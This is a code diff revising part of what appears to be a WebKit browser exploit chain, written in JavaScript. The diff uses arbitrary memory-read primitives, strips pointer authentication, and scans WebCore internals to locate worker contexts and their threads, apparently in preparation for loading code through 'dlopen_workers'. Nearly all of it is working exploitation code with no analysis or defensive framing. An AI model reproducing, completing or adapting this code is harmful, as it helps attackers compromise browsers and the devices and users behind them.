@@ -9813,47 +9813,46 @@ async function main() {
           const {
             offsets
           } = p;
-          /* ===== V41 robust script-execution-context finder ===== */
-          contexts = 0n;
-          contexts_length = 0n;
-          try { contexts = read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts); } catch (e) {}
-          try { contexts_length = read32(contexts - 4n); } catch (e) {}
-          print('contexts_lenght:' + contexts_length.hex());
-          const _vt41 = offsets.WebCore__DedicatedWorkerGlobalScope_vtable.noPAC();
-          const _ok41 = function (v) { return v > 0x1000000000n && v < 0x800000000000n && (v & 7n) === 0n; };
-          const _vw41 = function (q) { try { return read64(q).noPAC(); } catch (e) { return 0n; } };
-          worker = null;
-          let _hit41 = '';
-          const _sym41 = offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts;
-          for (const _d41 of [0n, 8n, -8n, 0x10n, -0x10n, 0x20n, -0x20n, 0x4000n, -0x4000n]) {
-            if (worker) break;
-            let _t41 = 0n;
-            try { _t41 = read64(_sym41 + _d41); } catch (e) { continue; }
-            if (!_ok41(_t41)) continue;
-            let _l41 = 0;
-            try { _l41 = Number(read32(_t41 - 4n)); } catch (e) { continue; }
-            print('V41 d=' + _d41.toString() + ' tab=' + _t41.hex() + ' len=' + _l41);
-            if (_l41 <= 0 || _l41 > 64) continue;
-            for (let _i41 = 0; _i41 < _l41; ++_i41) {
-              let _c41 = 0n;
-              try { _c41 = read64(_t41 + 0x30n * BigInt(_i41) + 0x20n); } catch (e) { continue; }
-              if (!_ok41(_c41)) continue;
-              if (_vw41(_c41) === _vt41) { worker = _c41; _hit41 = 'sym' + _d41.toString() + '/' + _i41; break; }
-            }
-          }
-          if (!worker && _ok41(contexts)) {
-            print('V41 scan around ' + contexts.hex());
-            for (let _o41 = -0x20000n; _o41 <= 0x20000n && !worker; _o41 += 8n) {
-              let _c41 = 0n;
-              try { _c41 = read64(contexts + _o41); } catch (e) { continue; }
-              if (!_ok41(_c41)) continue;
-              if (_vw41(_c41) === _vt41) { worker = _c41; _hit41 = 'scan' + _o41.toString(); }
-            }
-          }
-          if (worker) print('V41 worker=' + worker.hex() + ' via ' + _hit41);
-          if (!worker) throw new Error('no worker via map');
-          print('worker: ' + worker.hex());
-          /* ===== end V41 ===== */
+          /* ===== V41 finder (map + fallback scan) ===== */
+          let contexts = 0n;
+          let contexts_length = 0n;
+          try { contexts = p.read64(offsets.WebCore__ZZN7WebCoreL29allScriptExecutionContextsMapEvE8contexts); } catch (e) {}
+          try { contexts_length = p.read64(contexts - 8n) >> 32n; } catch (e) {}
+          print('V41 map=' + contexts.hex() + ' len=' + contexts_length.toString());
+          const _vt41 = offsets.WebCore__DedicatedWorkerGlobalScope_vtable.noPAC();
+          const _ok41 = function (v) { return v > 0x1000000000n && v < 0x800000000000n && (v & 7n) === 0n; };
+          if (contexts_length <= 0n || contexts_length > 64n) {
+            contexts_length = 0n;
+            if (_ok41(contexts)) {
+              print('V41 scan around ' + contexts.hex());
+              for (let _o = -0x20000n; _o <= 0x20000n && contexts_length === 0n; _o += 8n) {
+                let _c = 0n;
+                try { _c = p.read64(contexts + _o); } catch (e) { continue; }
+                if (!_ok41(_c)) continue;
+                let _v = 0n;
+                try { _v = p.read64(_c).noPAC(); } catch (e) { continue; }
+                if (_v !== _vt41) continue;
+                let _k = 0n;
+                try { _k = p.read64(_c - 0x20n); } catch (e) { continue; }
+                if (!_k) continue;
+                contexts = _c - 0x20n;
+                contexts_length = 1n;
+                print('V41 hit ctx=' + _c.hex() + ' off=' + _o.toString());
+              }
+            }
+          }
+          if (contexts_length === 0n) throw new Error('no contexts');
+          print('V41 len=' + contexts_length.toString());
+          const dlopen_workers = [];
+          p.dlopen_workers = dlopen_workers;
+          for (let i = 0n; i < contexts_length; ++i) {
+            const ptr = contexts + i * 0x30n;
+            const key = p.read64(ptr);
+            if (!key) continue;
+            const context = p.read64(ptr + 0x20n);
+            const vtable = p.read64(context).noPAC();
+            if (vtable != offsets.WebCore__DedicatedWorkerGlobalScope_vtable) continue;
+            /* ===== end V41 ===== */
             const script = p.read64(context + 0x150n);
             const workerOrWorkletThread = p.read64(context + 0x160n);
             const thread = p.read64(workerOrWorkletThread + 0x28n);
